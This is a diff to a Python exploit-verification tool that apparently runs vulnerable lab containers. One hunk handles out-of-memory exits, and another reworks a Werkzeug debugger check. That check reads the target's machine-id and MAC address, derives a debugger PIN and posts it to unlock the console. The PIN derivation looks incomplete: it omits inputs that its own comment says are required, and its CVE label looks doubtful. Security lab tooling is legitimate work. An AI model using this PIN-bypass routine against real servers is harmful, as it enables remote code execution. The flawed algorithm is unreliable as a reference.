@@ -2906,9 +2906,13 @@ def _bootstrap_generic_lab(source_dir: str, step, res: WpVerifyResult,
                 _out_lower = _cmd_out.lower()
                 _has_success = any(s in _out_lower for s in _SUCCESS_INDICATORS)
                 _has_fatal = any(s.lower() in _out_lower for s in _HARD_FAILURE_INDICATORS)
-                if _has_success and not _has_fatal:
-                    step(f"[WARN] setup_command {cmd!r} salio con codigo {r.returncode} pero "
-                         f"muestra indicadores de exito -- continuando (soft fail)")
+                # Exit 137 (SIGKILL/OOM) on a sleep/wait command means the container is
+                # under memory pressure but may still be running — treat as soft fail.
+                _is_wait_cmd = cmd.strip().startswith(("sleep ", "wait ", "sleep\t"))
+                _is_oom_kill = r.returncode == 137
+                if (_has_success and not _has_fatal) or (_is_wait_cmd and _is_oom_kill):
+                    step(f"[WARN] setup_command {cmd!r} salio con codigo {r.returncode} "
+                         f"{'(OOM/SIGKILL en sleep — continuando)' if _is_oom_kill else '(indicadores de exito)'}")
                     res.logs.append(f"setup_commands[{cmd!r}] soft-fail (rc={r.returncode}):\n"
                                     f"{_cmd_out[-400:]}")
                 else:
@@ -13381,24 +13385,32 @@ def verify_generic_werkzeug_debug_rce(
             _mac = lab.exec_in_container(
                 "sh -c 'cat /sys/class/net/eth0/address 2>/dev/null || ip link show eth0 2>/dev/null | grep link/ether | awk \"{print \\$2}\"'")
 
-            if _machine_id and _mac:
+            _pin_candidate = None
+            if _machine_id and _mac and isinstance(_machine_id, str) and isinstance(_mac, str):
                 step("intentando calcular PIN de Werkzeug desde machine-id + MAC...")
                 _machine_id = _machine_id.strip()
-                _mac_int = int(_mac.strip().replace(":", ""), 16)
-                # Werkzeug PIN calculation (CVE-2024-34069 PIN bypass technique)
-                # Requires: MAC address (as int), machine-id/cgroup ID, app module path
-                _probably_public = [str(_mac_int), _machine_id]
-                _rv_hash = _hash.sha1()
-                for _val in _probably_public:
-                    _rv_hash.update(_val.encode())
-                _rv_hash.update(b"cookiesalt")
-                _num = int(_rv_hash.hexdigest(), 16)
-                _pin_candidate = "-".join([
-                    str(_num % 10 ** 3).zfill(3),
-                    str((_num // 10 ** 3) % 10 ** 3).zfill(3),
-                    str((_num // 10 ** 6) % 10 ** 3).zfill(3),
-                ])
-                step(f"PIN candidato: {_pin_candidate} — probando...")
+                _mac_str = _mac.strip().replace(":", "")
+                _mac_int = 0
+                try:
+                    _mac_int = int(_mac_str, 16) if _mac_str else 0
+                except ValueError:
+                    step(f"MAC address no parseable: {_mac_str!r} — omitiendo cálculo de PIN")
+                    _machine_id = None
+                if _machine_id and _mac_int:
+                    # Werkzeug PIN calculation (CVE-2024-34069 PIN bypass technique)
+                    _probably_public = [str(_mac_int), _machine_id]
+                    _rv_hash = _hash.sha1()
+                    for _val in _probably_public:
+                        _rv_hash.update(_val.encode())
+                    _rv_hash.update(b"cookiesalt")
+                    _num = int(_rv_hash.hexdigest(), 16)
+                    _pin_candidate = "-".join([
+                        str(_num % 10 ** 3).zfill(3),
+                        str((_num // 10 ** 3) % 10 ** 3).zfill(3),
+                        str((_num // 10 ** 6) % 10 ** 3).zfill(3),
+                    ])
+                    step(f"PIN candidato: {_pin_candidate} — probando...")
+            if _pin_candidate:
                 try:
                     # Try to unlock with computed PIN (response not used)
                     _rq.post(
